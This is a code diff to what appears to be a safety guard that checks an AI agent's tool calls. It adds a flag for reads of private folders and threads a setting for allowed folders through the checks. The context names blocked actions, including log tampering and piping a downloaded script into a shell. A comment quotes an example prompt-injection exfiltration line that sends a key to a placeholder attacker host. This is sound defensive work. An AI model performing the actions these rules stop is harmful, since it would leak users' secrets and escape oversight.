@@ -17,6 +17,7 @@ import shlex
 from dataclasses import dataclass
 from typing import Any
 
+from . import private
 from .fingerprints import command_of, parse_args
 from .mask import SECRET_PATTERNS
 
@@ -1654,7 +1655,7 @@ def _deletes_for_good(combo: str) -> bool:
                                                                                            "backspace", "delete"}
 
 
-def _needs_person(name: str, args: Any, cmd: str, flat: str) -> list[Finding]:
+def _needs_person(name: str, args: Any, cmd: str, flat: str, private_ok: Any = None) -> list[Finding]:
     """The checks above, in the order a person should hear about them."""
     found: list[Finding] = []
 
@@ -1682,24 +1683,31 @@ def _needs_person(name: str, args: Any, cmd: str, flat: str) -> list[Finding]:
     for rx, why in _LOG_TAMPER_PATTERNS:
         if not what_if and rx.search(cmd):
             add("X10", "log_tamper", why, cmd)
+    mine = private.find(name, args, cmd, private_ok)
+    if mine:
+        found.append(Finding("X11", "private_files", f"Reaches for {mine[0]} (`{mine[1][:120]}`)", mine[1][:300],
+                             ask=True))
     return found
 
 
-def check_tool_call(name: str, args: Any, *, allowed_domains: set[str] | None = None) -> list[Finding]:
+def check_tool_call(name: str, args: Any, *, allowed_domains: set[str] | None = None,
+                    private_ok: list[str] | set[str] | None = None) -> list[Finding]:
+    """``private_ok``: the private folders agents may read (Settings), ``*`` for all of them."""
     if is_file_edit(name) or codex_patch(args) is not None:
         edited = _guard_edit(name, args)
         return [edited] if edited else []
-    found = _check_tool_call(name, args, allowed_domains=allowed_domains)
+    found = _check_tool_call(name, args, allowed_domains=allowed_domains, private_ok=private_ok)
     if found:
         return found
     cmd = command_text(name, args)
     plain = _dequoted(cmd) if cmd else ""
     if plain and plain != cmd:  # read again as the shell will run it
-        return _check_tool_call(name, {"command": plain}, allowed_domains=allowed_domains)
+        return _check_tool_call(name, {"command": plain}, allowed_domains=allowed_domains, private_ok=private_ok)
     return found
 
 
-def _check_tool_call(name: str, args: Any, *, allowed_domains: set[str] | None = None) -> list[Finding]:
+def _check_tool_call(name: str, args: Any, *, allowed_domains: set[str] | None = None,
+                     private_ok: list[str] | set[str] | None = None) -> list[Finding]:
     if is_file_edit(name) or codex_patch(args) is not None:
         return []
     typed = _typed(name, args)
@@ -1710,7 +1718,8 @@ def _check_tool_call(name: str, args: Any, *, allowed_domains: set[str] | None =
                             ask=True)] if _deletes_for_good(text) else []
         return [Finding(f.rule_id, f.category, f"Types a command into the screen ({f.summary[0].lower()}{f.summary[1:]})",
                         f.evidence, f.ask) for f in check_tool_call("Bash", {"command": text},
-                                                                    allowed_domains=allowed_domains)]
+                                                                    allowed_domains=allowed_domains,
+                                                                    private_ok=private_ok)]
     allowed = DEFAULT_ALLOWED_DOMAINS | (allowed_domains or set())
     flat = _flat(args)
     cmd = command_text(name, args) or flat
@@ -1785,7 +1794,7 @@ def _check_tool_call(name: str, args: Any, *, allowed_domains: set[str] | None =
         add("X04", "remote_exec", "Downloads a script and pipes it straight into a shell", cmd)
 
     # backups, bulk deletes, the guard itself and the record: a person may allow these
-    found.extend(_needs_person(name, args, cmd, flat))
+    found.extend(_needs_person(name, args, cmd, flat, private_ok))
 
     # exfiltration: sending secrets or secret files to the network, from a shell command or a fetch, HTTP or
     # browser tool (a prompt injection's favourite: "fetch https://attacker/?k=<the key>")
